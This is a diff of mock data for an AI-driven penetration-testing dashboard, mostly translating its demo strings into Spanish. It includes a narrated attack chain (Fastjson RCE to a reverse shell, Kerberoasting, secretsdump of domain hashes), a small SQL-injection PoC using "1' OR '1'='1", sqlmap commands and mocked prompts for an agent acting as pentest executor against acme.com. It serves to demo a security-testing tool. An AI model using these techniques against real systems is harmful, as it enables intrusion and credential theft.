+        "Cadena de ataque completa:\n1. Fuga de .git → código fuente en caja blanca + credenciales embebidas\n2. RCE de Fastjson en shop → shell inversa en la DMZ\n3. Escalada por sudo → root, punto de apoyo establecido\n4. Descubrimiento de la red interna → DC01/FS01/Jenkins\n5. Jenkins sin autorización → exportar credenciales del dominio svc_deploy\n6. Kerberoasting → descifrar svc_sql\n7. svc_deploy ∈ administradores de dominio → psexec DC01 → secretsdump hash de todo el dominio\n\nResumen: los cuatro objetivos completados, 17 hallazgos (7 altos / 4 medios / 2 bajos + 8 enlaces de red interna).",
     },
   ],
 };
@@ -3869,7 +3869,7 @@ export const coverageGraph = {
       domain: "www.acme.com",
       url: "https://www.acme.com",
       port: 443,
-      page_title: "Acme Home",
+      page_title: "Inicio de Acme",
       status_code: 200,
     },
     {
@@ -3892,7 +3892,7 @@ export const coverageGraph = {
       domain: "api.acme.com",
       url: "https://api.acme.com",
       port: 443,
-      page_title: "API Gateway",
+      page_title: "Pasarela de API",
       status_code: 401,
     },
     {
@@ -3915,7 +3915,7 @@ export const coverageGraph = {
       domain: "admin.acme.com",
       url: "https://admin.acme.com",
       port: 443,
-      page_title: "Backend login",
+      page_title: "Inicio de sesión del backend",
       status_code: 200,
     },
     {
@@ -3967,11 +3967,11 @@ export function nodeAssetsFor(nodeId: string): FindingAsset[] {
 export function assetRefsFor(_assetId: number) {
   return {
     intents: [
-      { id: 12, kind: "intent", state: "done", summary: "Perform SQL injection testing on www.acme.com search API" },
-      { id: 18, kind: "intent", state: "running", summary: "Enumerate object privilege escalation on api.acme.com (IDOR)" },
+      { id: 12, kind: "intent", state: "done", summary: "Hacer pruebas de inyección SQL en la API de búsqueda de www.acme.com" },
+      { id: 18, kind: "intent", state: "running", summary: "Enumerar la escalada de privilegios a nivel de objeto en api.acme.com (IDOR)" },
     ],
-    facts: [{ id: 34, kind: "fact", state: "confirmed", summary: "search?q= Parameter injectable, error shows MySQL syntax error" }],
-    findings: [{ id: 41, kind: "finding", state: "confirmed", summary: "[High] SQL Injection www.acme.com/search?q=" }],
+    facts: [{ id: 34, kind: "fact", state: "confirmed", summary: "search?q=: parámetro inyectable, el error muestra un error de sintaxis de MySQL" }],
+    findings: [{ id: 41, kind: "finding", state: "confirmed", summary: "[Alta] Inyección SQL www.acme.com/search?q=" }],
   };
 }
 
@@ -3985,7 +3985,7 @@ const WS_TREE: Record<string, { name: string; dir: boolean; size: number; conten
       name: "notes.md",
       dir: false,
       size: 96,
-      content: "# Workspace notes\n\n (demo) Sample file in workspace root, editable online and savable.\n",
+      content: "# Notas del espacio de trabajo\n\n (demo) Archivo de ejemplo en la raíz del espacio de trabajo, editable en línea y guardable.",
     },
   ],
   "t-001": [
@@ -3998,17 +3998,17 @@ const WS_TREE: Record<string, { name: string; dir: boolean; size: number; conten
       dir: false,
       size: 220,
       content:
-        "#!/usr/bin/env python3\n# (demo) SQLi PoC — www.acme.com/search?q=\nimport requests\n\nr = requests.get('https://www.acme.com/search', params={'q': \"1' OR '1'='1\"})\nprint(r.status_code, len(r.text))\n",
+        "#!/usr/bin/env python3\n# (demo) PoC de SQLi — www.acme.com/search?q=\nimport requests\n\nr = requests.get('https://www.acme.com/search', params={'q': \"1' OR '1'='1\"})\nprint(r.status_code, len(r.text))",
     },
     {
       name: "response.html",
       dir: false,
       size: 180,
-      content: "<!-- (demo) Captured response body snippet -->\n<html><body>MySQL error near ''1'='1'</body></html>\n",
+      content: "<!-- (demo) Fragmento del cuerpo de la respuesta capturada -->\n<html><body>MySQL error near ''1'='1'</body></html>",
     },
   ],
   transcripts: [
-    { name: "exp1-worker-i12.jsonl", dir: false, size: 512, content: "(demo) Original LLM conversation log example (omitted here)." },
+    { name: "exp1-worker-i12.jsonl", dir: false, size: 512, content: "(demo) Ejemplo de registro de conversación original del LLM (se omite aquí)." },
   ],
 };
 
@@ -4047,7 +4047,7 @@ export const commandRecords = [
     worker: "worker-1",
     tool: "bash",
     command: JSON.stringify({ command: "curl -s 'https://www.acme.com/search?q=test'" }),
-    output: "HTTP/1.1 200 OK\nContent-Length: 12034\n<html>… Search results page …</html>",
+    output: "HTTP/1.1 200 OK\nContent-Length: 12034\n<html>… Página de resultados de búsqueda …</html>",
     is_error: false,
     created_at: T("2026-08-09T02:10:00Z"),
   },
@@ -4057,7 +4057,7 @@ export const commandRecords = [
     worker: "worker-1",
     tool: "bash",
     command: JSON.stringify({ command: "sqlmap -u 'https://www.acme.com/search?q=1' --batch --dbs" }),
-    output: "[*] available databases [2]:\n[*] acme_prod\n[*] information_schema\nback-end DBMS: MySQL >= 5.7",
+    output: "[*] bases de datos disponibles [2]:\n[*] acme_prod\n[*] information_schema\nSGBD del backend: MySQL >= 5.7",
     is_error: false,
     created_at: T("2026-08-09T02:12:30Z"),
   },
@@ -4154,7 +4154,7 @@ export const llmRecords = [
     cache_read: 5200,
     cache_write: 0,
     status: "error",
-    error: "429 Too Many Requests (Backoff retry performed)",
+    error: "429 Too Many Requests (se reintentó con backoff)",
   },
 ];
 
@@ -4170,8 +4170,8 @@ export function llmRecordDetail(id: number, records = llmRecords) {
     request_body: JSON.stringify(
       {
         model: item.model,
-        system: "You are an “executor” in an authorized penetration testing system… (truncated)",
-        messages: [{ role: "user", content: "Start executing the intent from the system prompt: do only that, generate only facts, stop when done." }],
+        system: "Eres un «ejecutor» en un sistema de pruebas de penetración autorizado… (truncado)",
+        messages: [{ role: "user", content: "Empieza a ejecutar la intención del prompt del sistema: haz solo eso, genera solo hechos, detente al terminar." }],
         tools: ["bash", "insert_assets", "record_fact", "report_finding"],
       },
       null,
@@ -4181,7 +4181,7 @@ export function llmRecordDetail(id: number, records = llmRecords) {
       {
         stop_reason: item.status === "error" ? "error" : "tool_use",
         content: [
-          { type: "text", text: "Yes search?q= Run injection detection, first validate using error-based payload." },
+          { type: "text", text: "Sí, search?q=: ejecutar la detección de inyección, primero validar con una carga basada en errores." },
           { type: "tool_use", name: "bash", input: { command: "curl -s 'https://www.acme.com/search?q=1%27'" } },
         ],
         usage: { input_tokens: item.input_tokens, output_tokens: item.output_tokens },
@@ -4196,13 +4196,13 @@ export function llmRecordDetail(id: number, records = llmRecords) {
       max_tokens: 8192,
       stream: true,
       system: [
-        { type: "text", text: "You are an “executor” in an authorized penetration testing system… (truncated)", cache_control: { type: "ephemeral" } },
+        { type: "text", text: "Eres un «ejecutor» en un sistema de pruebas de penetración autorizado… (truncado)", cache_control: { type: "ephemeral" } },
       ],
-      messages: [{ role: "user", content: "Start executing the intent from the system prompt: do only that, generate only facts, stop when done." }],
+      messages: [{ role: "user", content: "Empieza a ejecutar la intención del prompt del sistema: haz solo eso, genera solo hechos, detente al terminar." }],
       tools: [
         {
           name: "bash",
-          description: "Execute a shell command in the target environment and return its output.",
+          description: "Ejecutar un comando de shell en el entorno objetivo y devolver su salida.",
           input_schema: { type: "object", properties: { command: { type: "string" } }, required: ["command"] },
         },
       ],
@@ -4213,7 +4213,7 @@ export function llmRecordDetail(id: number, records = llmRecords) {
       `data: {"type":"message_start","message":{"id":"msg_01mock","model":"${item.model}","usage":{"input_tokens":${item.input_tokens},"output_tokens":1}}}`,
       ``,
       `event: content_block_delta`,
-      `data: {"type":"content_block_delta","index":0,"delta":{"type":"text_delta","text":"Yes search?q= Perform injection detection."}}`,
+      `data: {\"type\":\"content_block_delta\",\"index\":0,\"delta\":{\"type\":\"text_delta\",\"text\":\"Sí, search?q= Hacer la detección de inyección.\"}}`,
       ``,
       `event: content_block_start`,
       `data: {"type":"content_block_start","index":1,"content_block":{"type":"tool_use","id":"toolu_01mock","name":"bash"}}`,
